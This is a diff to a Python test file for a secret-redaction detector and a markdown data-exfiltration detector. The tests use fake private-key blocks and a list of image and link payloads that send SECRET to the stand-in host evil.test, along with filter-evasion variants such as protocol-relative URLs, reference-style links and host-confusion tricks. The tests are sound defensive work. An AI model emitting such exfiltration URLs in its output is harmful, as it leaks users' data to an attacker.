@@ -87,6 +87,29 @@ def test_secret_hint_does_not_reveal_full_value():
     assert "aaaabbbbccccddddeeeeffff" not in d.excerpt
 
 
+@pytest.mark.parametrize("label", ["", "RSA ", "EC ", "OPENSSH ", "ENCRYPTED "])
+def test_private_key_body_is_redacted(label):
+    text = f"before\n-----BEGIN {label}PRIVATE KEY-----\nMIIfakebody123\nfakebody456\n-----END {label}PRIVATE KEY-----\nafter"
+    result = SecretDetector().scan(text)
+    assert result.redacted_text == "before\n[PRIVATE_KEY]\nafter"
+    assert "fakebody" not in result.detections[0].excerpt
+
+
+def test_pgp_private_key_block_is_redacted():
+    text = "-----BEGIN PGP PRIVATE KEY BLOCK-----\nfakebody\n-----END PGP PRIVATE KEY BLOCK-----"
+    assert SecretDetector().scan(text).redacted_text == "[PRIVATE_KEY]"
+
+
+def test_truncated_private_key_is_redacted_to_end():
+    text = "key: -----BEGIN PRIVATE KEY-----\nMIIfakebody123"
+    assert SecretDetector().scan(text).redacted_text == "key: [PRIVATE_KEY]"
+
+
+def test_text_between_two_private_keys_is_kept():
+    key = "-----BEGIN PRIVATE KEY-----\nfakebody\n-----END PRIVATE KEY-----"
+    assert SecretDetector().scan(f"{key}\nkeep me\n{key}").redacted_text == "[PRIVATE_KEY]\nkeep me\n[PRIVATE_KEY]"
+
+
 # --- output exfil ---------------------------------------------------------- #
 
 def test_markdown_image_exfil_is_high():
@@ -94,6 +117,38 @@ def test_markdown_image_exfil_is_high():
     result = MarkdownExfilDetector().scan(text)
     assert "data-exfiltration" in cats(result)
     assert result.detections[0].severity == Severity.HIGH
+
+
+@pytest.mark.parametrize("text", [
+    "![x](https://evil.test/c?data=SECRET)",
+    "![x](https://evil.test/SECRET.png)",                       # data in the path
+    "![x](//evil.test/SECRET)",                                 # protocol-relative
+    "![x]( <HTTPS://evil.test/SECRET> \"title\")",
+    "![a [b] c](https://evil.test/SECRET)",
+    "![x](https://evil.test/SECRET \"a (b) c\")",
+    "<img alt=x src='https://evil.test/SECRET'>",
+    "![x][r]\n\n[r]: https://evil.test/SECRET",                  # reference-style image
+    "[click](https://evil.test/c?data=SECRET)",
+    "[click](https://evil.test/a(b)?data=SECRET)",
+    "[![x](https://evil.test/a.png)](https://evil.test/?SECRET)",
+    "[click][r]\n\n[r]: https://evil.test/?d=SECRET",
+    "![x](https://cdn.myapp.com:a@evil.test/SECRET)",           # allowed host as fake credentials
+    "![x](https://evil.test\\@cdn.myapp.com/SECRET)",           # browsers read \ as /
+])
+def test_exfil_urls_are_removed(text):
+    result = MarkdownExfilDetector(allowed_hosts={"cdn.myapp.com"}).scan(text)
+    assert "SECRET" not in result.redacted_text and "evil.test" not in result.redacted_text
+    assert all("SECRET" not in d.excerpt for d in result.detections)
+
+
+def test_plain_link_is_flagged_but_kept():
+    result = MarkdownExfilDetector().scan("See [the docs](https://docs.python.org/3/).")
+    assert result.detections and result.redacted_text is None
+
+
+def test_removing_a_link_keeps_the_surrounding_text():
+    result = MarkdownExfilDetector().scan("Before [click me](https://evil.test/?d=1) after")
+    assert result.redacted_text == "Before [click me] [LINK_REMOVED] after"
 
 
 def test_markdown_allowed_host_is_ignored():
